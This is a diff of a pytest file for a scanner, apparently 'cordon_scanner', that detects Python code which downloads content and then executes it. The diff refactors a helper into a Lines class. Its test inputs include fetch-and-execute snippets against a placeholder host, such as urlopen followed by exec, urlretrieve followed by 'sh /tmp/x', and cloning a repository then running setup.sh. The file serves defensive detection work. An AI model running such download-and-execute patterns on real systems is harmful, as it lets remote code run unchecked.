@@ -9,8 +9,10 @@ import pytest
 from cordon_scanner.detect.code.download_flow import PythonDownloads
 
 
-def source(*lines: str) -> str:
-    return "\n".join(lines) + "\n"
+class Lines:
+    @staticmethod
+    def source(*lines: str) -> str:
+        return "\n".join(lines) + "\n"
 
 
 FETCH = 'data = urllib.request.urlopen("http://a.invalid/x").read()'
@@ -22,15 +24,15 @@ class TestWhatRunsADownload:
         ("text", "runs"),
         [
             # a downloaded value handed to a dynamic run
-            (source(IMPORTS, FETCH, "exec(data)"), [4]),
-            (source(IMPORTS, FETCH, "eval(data)"), [4]),
-            (source(IMPORTS, FETCH, "exec(compile(data, 'x', 'exec'))"), [4]),
-            (source(IMPORTS, "exec('print(1)')"), []),
+            (Lines.source(IMPORTS, FETCH, "exec(data)"), [4]),
+            (Lines.source(IMPORTS, FETCH, "eval(data)"), [4]),
+            (Lines.source(IMPORTS, FETCH, "exec(compile(data, 'x', 'exec'))"), [4]),
+            (Lines.source(IMPORTS, "exec('print(1)')"), []),
             # a value that is parsed or printed is data
-            (source(IMPORTS, FETCH, "print(len(data))"), []),
+            (Lines.source(IMPORTS, FETCH, "print(len(data))"), []),
             # a file written by urlretrieve, then run
             (
-                source(
+                Lines.source(
                     IMPORTS,
                     'urllib.request.urlretrieve("http://a.invalid/x", "/tmp/x")',
                     'subprocess.run(["/tmp/x"])',
@@ -38,7 +40,7 @@ class TestWhatRunsADownload:
                 [4],
             ),
             (
-                source(
+                Lines.source(
                     IMPORTS,
                     'urllib.request.urlretrieve("http://a.invalid/x", "/tmp/x")',
                     'os.system("sh /tmp/x")',
@@ -46,7 +48,7 @@ class TestWhatRunsADownload:
                 [4],
             ),
             (
-                source(
+                Lines.source(
                     IMPORTS,
                     'urllib.request.urlretrieve("http://a.invalid/x", "/tmp/x")',
                     'os.system("echo hi")',
@@ -55,7 +57,7 @@ class TestWhatRunsADownload:
             ),
             # a file written through a handle
             (
-                source(
+                Lines.source(
                     IMPORTS,
                     FETCH,
                     'with open("/tmp/x", "wb") as f:',
@@ -65,7 +67,7 @@ class TestWhatRunsADownload:
                 [6],
             ),
             (
-                source(
+                Lines.source(
                     IMPORTS,
                     FETCH,
                     'f = open("/tmp/x", "wb")',
@@ -75,7 +77,7 @@ class TestWhatRunsADownload:
                 [6],
             ),
             (
-                source(
+                Lines.source(
                     IMPORTS,
                     FETCH,
                     'f = open("/tmp/x", mode="ab")',
@@ -85,7 +87,7 @@ class TestWhatRunsADownload:
                 [6],
             ),
             (
-                source(
+                Lines.source(
                     IMPORTS,
                     FETCH,
                     'f = open("/tmp/x", "rb")',
@@ -95,7 +97,7 @@ class TestWhatRunsADownload:
                 [],
             ),
             (
-                source(
+                Lines.source(
                     IMPORTS,
                     FETCH,
                     'f = open("/tmp/x", "wb")',
@@ -105,7 +107,7 @@ class TestWhatRunsADownload:
                 [],
             ),
             (
-                source(
+                Lines.source(
                     IMPORTS,
                     'r = urllib.request.urlopen("http://a.invalid/x")',
                     'with open("/tmp/x", "wb") as f:',
@@ -116,13 +118,13 @@ class TestWhatRunsADownload:
             ),
             # a path written by pathlib
             (
-                source(
+                Lines.source(
                     IMPORTS, FETCH, 'Path("/tmp/x").write_bytes(data)', 'subprocess.run(["/tmp/x"])'
                 ),
                 [5],
             ),
             (
-                source(
+                Lines.source(
                     IMPORTS,
                     FETCH,
                     'p = Path("/tmp/x")',
@@ -132,7 +134,7 @@ class TestWhatRunsADownload:
                 [6],
             ),
             (
-                source(
+                Lines.source(
                     IMPORTS,
                     FETCH,
                     'Path("/tmp/x").write_text("fixed")',
@@ -142,7 +144,7 @@ class TestWhatRunsADownload:
             ),
             # a copy or a move carries it
             (
-                source(
+                Lines.source(
                     IMPORTS,
                     'urllib.request.urlretrieve("http://a.invalid/x", "/tmp/x")',
                     'shutil.copy("/tmp/x", "/tmp/y")',
@@ -151,7 +153,7 @@ class TestWhatRunsADownload:
                 [5],
             ),
             (
-                source(
+                Lines.source(
                     IMPORTS,
                     'urllib.request.urlretrieve("http://a.invalid/x", "/tmp/x")',
                     'shutil.move("/tmp/x", "/tmp/y")',
@@ -160,7 +162,7 @@ class TestWhatRunsADownload:
                 [5],
             ),
             (
-                source(
+                Lines.source(
                     IMPORTS,
                     'urllib.request.urlretrieve("http://a.invalid/x", "/tmp/x")',
                     'shutil.copy("/tmp/other", "/tmp/y")',
@@ -170,7 +172,7 @@ class TestWhatRunsADownload:
             ),
             # an unpacked folder
             (
-                source(
+                Lines.source(
                     IMPORTS,
                     'urllib.request.urlretrieve("http://a.invalid/a.zip", "/tmp/a.zip")',
                     'shutil.unpack_archive("/tmp/a.zip", "/tmp/d")',
@@ -179,7 +181,7 @@ class TestWhatRunsADownload:
                 [5],
             ),
             (
-                source(
+                Lines.source(
                     IMPORTS,
                     'urllib.request.urlretrieve("http://a.invalid/a.zip", "/tmp/a.zip")',
                     'shutil.unpack_archive("/tmp/a.zip", extract_dir="/tmp/d")',
@@ -188,7 +190,7 @@ class TestWhatRunsADownload:
                 [5],
             ),
             (
-                source(
+                Lines.source(
                     IMPORTS,
                     'urllib.request.urlretrieve("http://a.invalid/a.zip", "/tmp/a.zip")',
                     'shutil.unpack_archive("/tmp/a.zip")',
@@ -197,7 +199,7 @@ class TestWhatRunsADownload:
                 [5],
             ),
             (
-                source(
+                Lines.source(
                     IMPORTS,
                     'urllib.request.urlretrieve("http://a.invalid/a.tgz", "/tmp/a.tgz")',
                     'tar = tarfile.open("/tmp/a.tgz")',
@@ -208,7 +210,7 @@ class TestWhatRunsADownload:
             ),
             # a checkout
             (
-                source(
+                Lines.source(
                     IMPORTS,
                     "import git",
                     'git.Repo.clone_from("http://a.invalid/r.git", "/tmp/r")',
@@ -217,7 +219,7 @@ class TestWhatRunsADownload:
                 [5],
             ),
             (
-                source(
+                Lines.source(
                     IMPORTS,
                     'subprocess.run(["git", "clone", "http://a.invalid/r.git", "/tmp/r"])',
                     'subprocess.run(["/tmp/r/setup.sh"])',
@@ -225,7 +227,7 @@ class TestWhatRunsADownload:
                 [4],
             ),
             (
-                source(
+                Lines.source(
                     IMPORTS,
                     'subprocess.run(["git", "clone", "--depth", "1", "http://a.invalid/r.git", "/tmp/r"])',
                     'subprocess.run(["/tmp/r/setup.sh"])',
@@ -233,7 +235,7 @@ class TestWhatRunsADownload:
                 [4],
             ),
             (
-                source(
+                Lines.source(
                     IMPORTS,
                     'subprocess.run(["git", "clone", "http://a.invalid/r.git"])',
                     'subprocess.run(["r/setup.sh"])',
@@ -241,20 +243,20 @@ class TestWhatRunsADownload:
                 [4],
             ),
             (
-                source(
+                Lines.source(
                     IMPORTS, 'subprocess.run(["git", "clone"])', 'subprocess.run(["r/setup.sh"])'
                 ),
                 [],
             ),
             (
-                source(
+                Lines.source(
                     IMPORTS, 'subprocess.run(["git", "status"])', 'subprocess.run(["r/setup.sh"])'
                 ),
                 [],
             ),
             # run from inside a checkout
             (
-                source(
+                Lines.source(
                     IMPORTS,
                     'git.Repo.clone_from("http://a.invalid/r.git", "/tmp/r")',
                     'os.chdir("/tmp/r")',
@@ -263,7 +265,7 @@ class TestWhatRunsADownload:
                 [5],
             ),
             (
-                source(
+                Lines.source(
                     IMPORTS,
                     'git.Repo.clone_from("http://a.invalid/r.git", "/tmp/r")',
                     'os.chdir("/tmp/other")',
@@ -272,7 +274,7 @@ class TestWhatRunsADownload:
                 [],
             ),
             (
-                source(
+                Lines.source(
                     IMPORTS,
                     'git.Repo.clone_from("http://a.invalid/r.git", "/tmp/r")',
                     'os.chdir("/tmp/r")',
@@ -282,7 +284,7 @@ class TestWhatRunsADownload:
             ),
             # making a download executable has one purpose
             (
-                source(
+                Lines.source(
                     IMPORTS,
                     'urllib.request.urlretrieve("http://a.invalid/x", "/tmp/x")',
                     'os.chmod("/tmp/x", 0o755)',
@@ -290,7 +292,7 @@ class TestWhatRunsADownload:
                 [4],
             ),
             (
-                source(
+                Lines.source(
                     IMPORTS,
                     'urllib.request.urlretrieve("http://a.invalid/x", "/tmp/x")',
                     'os.chmod("/tmp/x", 0o644)',
@@ -298,7 +300,7 @@ class TestWhatRunsADownload:
                 [],
             ),
             (
-                source(
+                Lines.source(
                     IMPORTS,
                     'urllib.request.urlretrieve("http://a.invalid/x", "/tmp/x")',
                     'os.chmod("/tmp/x", stat.S_IRWXU)',
@@ -306,7 +308,7 @@ class TestWhatRunsADownload:
                 [4],
             ),
             (
-                source(
+                Lines.source(
                     IMPORTS,
                     'urllib.request.urlretrieve("http://a.invalid/x", "/tmp/x")',
                     'os.chmod("/tmp/other", 0o755)',
@@ -314,7 +316,7 @@ class TestWhatRunsADownload:
                 [],
             ),
             # a runner named bare is not read as a process runner
-            (source("from subprocess import run", 'run(["/tmp/x"])'), []),
+            (Lines.source("from subprocess import run", 'run(["/tmp/x"])'), []),
         ],
     )
     def test_each_shape(self, text: str, runs: list[int]) -> None:
@@ -329,36 +331,46 @@ class TestWhatLetsADownloadLeave:
         ("text", "stays"),
         [
             # only printed, measured or logged
-            (source(IMPORTS, "def f():", f"    {FETCH}", "    print(len(data))"), True),
-            (source(IMPORTS, "def f():", f"    {FETCH}", "    n = len(data)"), True),
+            (Lines.source(IMPORTS, "def f():", f"    {FETCH}", "    print(len(data))"), True),
+            (Lines.source(IMPORTS, "def f():", f"    {FETCH}", "    n = len(data)"), True),
             # returned, yielded, kept on an object, a subscript or a module name
-            (source(IMPORTS, "def f():", f"    {FETCH}", "    return data"), False),
-            (source(IMPORTS, "def f():", f"    {FETCH}", "    yield data"), False),
-            (source(IMPORTS, "def f():", f"    {FETCH}", "    yield from [data]"), False),
-            (source(IMPORTS, "class C: pass", "c = C()", FETCH, "c.body = data"), False),
-            (source(IMPORTS, "cache = {}", FETCH, "cache['k'] = data"), False),
-            (source(IMPORTS, FETCH), False),
+            (Lines.source(IMPORTS, "def f():", f"    {FETCH}", "    return data"), False),
+            (Lines.source(IMPORTS, "def f():", f"    {FETCH}", "    yield data"), False),
+            (Lines.source(IMPORTS, "def f():", f"    {FETCH}", "    yield from [data]"), False),
+            (Lines.source(IMPORTS, "class C: pass", "c = C()", FETCH, "c.body = data"), False),
+            (Lines.source(IMPORTS, "cache = {}", FETCH, "cache['k'] = data"), False),
+            (Lines.source(IMPORTS, FETCH), False),
             (
-                source(IMPORTS, "def f():", f"    {FETCH}", "    local = data", "    print(local)"),
+                Lines.source(
+                    IMPORTS, "def f():", f"    {FETCH}", "    local = data", "    print(local)"
+                ),
                 True,
             ),
             (
-                source(IMPORTS, "def f():", "    global kept", f"    {FETCH}", "    kept = data"),
+                Lines.source(
+                    IMPORTS, "def f():", "    global kept", f"    {FETCH}", "    kept = data"
+                ),
                 False,
             ),
             (
-                source(
+                Lines.source(
                     IMPORTS, "value: bytes = urllib.request.urlopen('http://a.invalid/x').read()"
                 ),
                 False,
             ),
             # written to a path, or handed to a call the flow does not resolve
-            (source(IMPORTS, 'urllib.request.urlretrieve("http://a.invalid/x", "/tmp/x")'), False),
-            (source(IMPORTS, "def f():", f"    {FETCH}", "    unknown_call(data)"), False),
-            (source(IMPORTS, "def f():", f"    {FETCH}", "    unknown_call(body=data)"), False),
-            (source(IMPORTS, "def f():", f"    {FETCH}", "    print(data)"), True),
             (
-                source(
+                Lines.source(IMPORTS, 'urllib.request.urlretrieve("http://a.invalid/x", "/tmp/x")'),
+                False,
+            ),
+            (Lines.source(IMPORTS, "def f():", f"    {FETCH}", "    unknown_call(data)"), False),
+            (
+                Lines.source(IMPORTS, "def f():", f"    {FETCH}", "    unknown_call(body=data)"),
+                False,
+            ),
+            (Lines.source(IMPORTS, "def f():", f"    {FETCH}", "    print(data)"), True),
+            (
+                Lines.source(
                     IMPORTS,
                     "def f():",
                     f"    {FETCH}",
@@ -367,10 +379,10 @@ class TestWhatLetsADownloadLeave:
                 ),
                 True,
             ),
-            (source(IMPORTS, "def f():", f"    {FETCH}", "    return lambda: data"), False),
-            (source(IMPORTS, "def f():", f"    {FETCH}", "    g = lambda: data"), False),
+            (Lines.source(IMPORTS, "def f():", f"    {FETCH}", "    return lambda: data"), False),
+            (Lines.source(IMPORTS, "def f():", f"    {FETCH}", "    g = lambda: data"), False),
             # run: reported by the run, not as a leak
-            (source(IMPORTS, "def f():", f"    {FETCH}", "    exec(data)"), False),
+            (Lines.source(IMPORTS, "def f():", f"    {FETCH}", "    exec(data)"), False),
             # a download that parses to nothing
             ("def (:\n", False),
         ],
@@ -387,7 +399,7 @@ class TestTheRestOfThePythonShapes:
         [
             # a path kept in a name
             (
-                source(
+                Lines.source(
                     IMPORTS,
                     'X = "/tmp/x"',
                     'urllib.request.urlretrieve("http://a.invalid/x", X)',
@@ -397,7 +409,7 @@ class TestTheRestOfThePythonShapes:
             ),
             # a loop over a download
             (
-                source(
+                Lines.source(
                     IMPORTS,
                     'for chunk in urllib.request.urlopen("http://a.invalid/x"):',
                     "    exec(chunk)",
@@ -406,11 +418,13 @@ class TestTheRestOfThePythonShapes:
             ),
             # an open with no path, a write to a handle never opened here, a with that names no handle
             (
-                source(IMPORTS, FETCH, "f = open()", "f.write(data)", 'subprocess.run(["/tmp/x"])'),
+                Lines.source(
+                    IMPORTS, FETCH, "f = open()", "f.write(data)", 'subprocess.run(["/tmp/x"])'
+                ),
                 [],
             ),
             (
-                source(
+                Lines.source(
                     IMPORTS,
                     'r = urllib.request.urlopen("http://a.invalid/x")',
                     "shutil.copyfileobj(r, g)",
@@ -419,7 +433,7 @@ class TestTheRestOfThePythonShapes:
                 [],
             ),
             (
-                source(
+                Lines.source(
                     IMPORTS,
                     FETCH,
                     'with open("/tmp/x", "wb"):',
@@ -429,11 +443,11 @@ class TestTheRestOfThePythonShapes:
                 [],
             ),
             # a module loaded from a downloaded file
-            (source(IMPORTS, "import runpy", DOWNLOAD, 'runpy.run_module("x")'), [5]),
-            (source(IMPORTS, "import runpy", DOWNLOAD, 'runpy.run_module("other")'), []),
-            (source(IMPORTS, "import runpy", DOWNLOAD, 'runpy.run_path("/tmp/x.py")'), [5]),
+            (Lines.source(IMPORTS, "import runpy", DOWNLOAD, 'runpy.run_module("x")'), [5]),
+            (Lines.source(IMPORTS, "import runpy", DOWNLOAD, 'runpy.run_module("other")'), []),
+            (Lines.source(IMPORTS, "import runpy", DOWNLOAD, 'runpy.run_path("/tmp/x.py")'), [5]),
             (
-                source(
+                Lines.source(
                     IMPORTS,
                     "import importlib.util",
                     DOWNLOAD,
@@ -444,7 +458,7 @@ class TestTheRestOfThePythonShapes:
                 [7],
             ),
             (
-                source(
+                Lines.source(
                     IMPORTS,
                     DOWNLOAD,
                     "loader = SourceFileLoader('x', '/tmp/x.py')",
@@ -452,9 +466,9 @@ class TestTheRestOfThePythonShapes:
                 ),
                 [5],
             ),
-            (source(IMPORTS, "for x in [1, 2]:", "    exec('pass')"), []),
+            (Lines.source(IMPORTS, "for x in [1, 2]:", "    exec('pass')"), []),
             (
-                source(
+                Lines.source(
                     IMPORTS,
                     'subprocess.run(["git", "clone", "--help"])',
                     'subprocess.run(["r/setup.sh"])',
@@ -462,11 +476,13 @@ class TestTheRestOfThePythonShapes:
                 [],
             ),
             # a call that is not a name or an attribute
-            (source(IMPORTS, FETCH, "handlers['a']()()", "print(1)"), []),
+            (Lines.source(IMPORTS, FETCH, "handlers['a']()()", "print(1)"), []),
         ],
     )
     def test_each_shape(self, text: str, runs: list[int]) -> None:
         assert PythonDownloads.runs(text) == runs
 
     def test_a_bare_return_leaves_nothing(self) -> None:
-        assert PythonDownloads.nothing_reaches_a_sink(source("def f():", "    return")) is True
+        assert (
+            PythonDownloads.nothing_reaches_a_sink(Lines.source("def f():", "    return")) is True
+        )
